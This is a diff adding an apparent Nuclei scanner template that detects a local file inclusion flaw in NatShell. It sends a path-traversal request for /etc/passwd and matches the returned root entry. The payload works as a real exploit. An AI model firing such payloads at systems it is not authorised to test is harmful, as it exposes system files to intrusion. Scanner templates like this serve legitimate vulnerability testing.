@@ -1,0 +1,30 @@
+id: natshell-path-traversal
+name: NatShell - Local File Inclusion
+author: pikpikcu
+severity: high
+description: NatShell is vulnerable to local file inclusion.
+tags:
+- natshell
+- lfi
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s/g4YNI6UBqIQcKL0TRkKWlw
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /download.php?file=../../../../../etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:toor:[x*]:0:0)
+  - type: status
+    status:
+    - 200
